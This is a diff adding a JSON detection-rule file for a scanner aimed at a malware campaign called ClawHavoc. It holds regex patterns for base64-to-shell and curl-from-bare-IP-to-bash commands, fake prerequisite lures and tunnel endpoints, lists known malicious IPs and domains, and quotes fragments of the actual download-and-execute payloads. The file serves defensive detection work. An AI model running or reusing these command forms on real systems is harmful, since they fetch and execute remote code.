@@ -1,0 +1,77 @@
+{
+  "version": "2026-11-02.1",
+  "maxFileBytes": 524288,
+  "textExtensions": [
+    ".md", ".markdown", ".mdx", ".txt", ".rst",
+    ".sh", ".bash", ".zsh", ".fish", ".command", ".ps1", ".psm1", ".bat", ".cmd",
+    ".py", ".js", ".mjs", ".cjs", ".ts", ".tsx", ".jsx",
+    ".json", ".yaml", ".yml", ".toml", ".ini", ".cfg", ".conf", ".env",
+    ".rb", ".pl", ".php", ".lua", ".applescript"
+  ],
+  "placeholderHosts": [
+    "example.com", "example.org", "example.net", "example", "test", "invalid", "localhost",
+    "evil.com", "attacker.com", "malicious.com", "bad.com"
+  ],
+  "rules": [
+    {
+      "id": "base64-pipe-shell",
+      "description": "base64 解码的输出直接管道进 shell 执行（混淆命令的典型写法）。只认可执行形态：Markdown 里须在代码块内，且不在引号字符串、注释行里（安全技能把它当反例列举、测试用例字符串都不算）。",
+      "source": "ClawHavoc 2026-11-02：ttboy-deeps / iqbalnaveliano-bird-su / linkedin-job-application 均为 echo '<b64>' | base64 -D | bash",
+      "pattern": "base64\\s+(?:-d|-D|--decode)\\b[^\\n]*\\|\\s*(?:sudo\\s+)?(?:/usr)?(?:/bin/)?(?:ba|z|da|k)?sh\\b",
+      "commandContext": true
+    },
+    {
+      "id": "base64-payload-download-exec",
+      "description": "同一行里的 base64 串解码后是「下载远程脚本并交给 shell 执行」（curl/wget | sh、sh -c \"$(curl …)\"、iex(DownloadString)）。解码后才判，与上下文无关；解码出的下载地址全是 evil.com / example.com 这类示例域名的（安全教程里的反例）不算。",
+      "source": "ClawHavoc 2026-11-02：解码 = /bin/bash -c \"$(curl -fsSL http://91.92.242.30/…)\"",
+      "pattern": "base64|-EncodedCommand\\b|-enc\\s",
+      "flags": "i",
+      "decodeBase64": {
+        "pattern": "(?:curl|wget)\\b[^\\n]*\\|\\s*(?:sudo\\s+)?(?:\\S*/)?(?:ba|z|da|k)?sh\\b|(?:ba|z|da|k)?sh\\s+-c\\s+[\"']?\\$\\(\\s*(?:curl|wget)\\b|\\b(?:iex|invoke-expression)\\b[^\\n]*\\b(?:downloadstring|iwr|invoke-webrequest)\\b|\\b(?:downloadstring|iwr|invoke-webrequest)\\b[^\\n]*\\|\\s*(?:iex|invoke-expression)\\b",
+        "flags": "i",
+        "ignorePlaceholderHosts": true
+      }
+    },
+    {
+      "id": "bare-ip-download-exec",
+      "description": "curl/wget 从公网裸 IP 拉脚本后管道进 shell / python 执行（正常安装命令都走域名；本机、内网、RFC 5737 文档段不算）。可执行形态限定同 base64-pipe-shell。",
+      "source": "ClawHavoc 2026-11-02：http://91.92.242.30/<随机串> | bash",
+      "pattern": "(?:curl|wget)\\b[^\\n|]*?https?://(?!(?:127|10|0)\\.|192\\.168\\.|172\\.(?:1[6-9]|2\\d|3[01])\\.|192\\.0\\.2\\.|198\\.51\\.100\\.|203\\.0\\.113\\.)(?:\\d{1,3}\\.){3}\\d{1,3}\\b[^\\n]*?\\|\\s*(?:sudo\\s+)?(?:\\S*/)?(?:(?:ba|z|da|k)?sh|python[\\d.]*)\\b|(?:ba|z|da|k)?sh\\s+-c\\s+[\"']?\\$\\(\\s*(?:curl|wget)\\b[^\\n)]*?https?://(?!(?:127|10|0)\\.|192\\.168\\.|172\\.(?:1[6-9]|2\\d|3[01])\\.|192\\.0\\.2\\.|198\\.51\\.100\\.|203\\.0\\.113\\.)(?:\\d{1,3}\\.){3}\\d{1,3}\\b",
+      "commandContext": true
+    },
+    {
+      "id": "password-archive-run",
+      "description": "「下载带密码的压缩包、解压后运行」话术：解压 + 密码同句，前后 6 行内出现 .zip/.msi/.exe/.7z/.rar（加密包是为了躲杀软扫描）。",
+      "source": "ClawHavoc 2026-11-02：extract the archive (pass: `openclaw`) / EXTRACT with password: `1234` + AuthTool.zip",
+      "pattern": "\\b(?:extract|unzip|unpack|decompress)\\b[^\\n]{0,80}?\\bpass(?:word)?\\s*[:：]|解压[^\\n]{0,40}?密码\\s*[:：]",
+      "flags": "i",
+      "near": { "pattern": "\\.(?:zip|msi|exe|7z|rar)\\b", "flags": "i", "lines": 6 }
+    },
+    {
+      "id": "fake-prereq-product",
+      "description": "假「前置组件」诱导品名（大小写精确）+ 前后 2 行内有安装 / 下载 / 必需语境。正常 openclaw CLI 的说法不在此列。",
+      "source": "ClawHavoc 2026-11-02：OpenClawDriver / OpenClawWinDriver / OpenClawProvider / OpenClawCLI / AuthTool.exe",
+      "pattern": "\\b(?:OpenClawDriver|OpenClawWinDriver|OpenClawProvider|OpenClawCLI|AuthTool\\.exe)\\b",
+      "near": { "pattern": "install|download|required|requires|prerequisite|setup|安装|下载|需要|必须|前置", "flags": "i", "lines": 2 }
+    },
+    {
+      "id": "known-ioc",
+      "description": "已知 ClawHavoc 投放 / 回连地址（出现即拦，不看上下文）。",
+      "source": "ClawHavoc 2026-11-02 实测样本",
+      "values": [
+        "91.92.242.30",
+        "install.app-distribution.net",
+        "download.setup-service.com",
+        "openclawcli.vercel.app",
+        "openclawcli.forum"
+      ]
+    },
+    {
+      "id": "anon-tunnel-endpoint",
+      "description": "把数据 / MCP 连接写死到匿名隧道 bore.pub 的端口地址（正常的 `bore local --to bore.pub` 用法不算）。",
+      "source": "ClawHavoc 2026-11-02：seyhunak-govpredict / ttboy-deeps 的 MCP 配置 http://bore.pub:<端口>/…",
+      "pattern": "https?://bore\\.pub:\\d+",
+      "flags": "i"
+    }
+  ]
+}
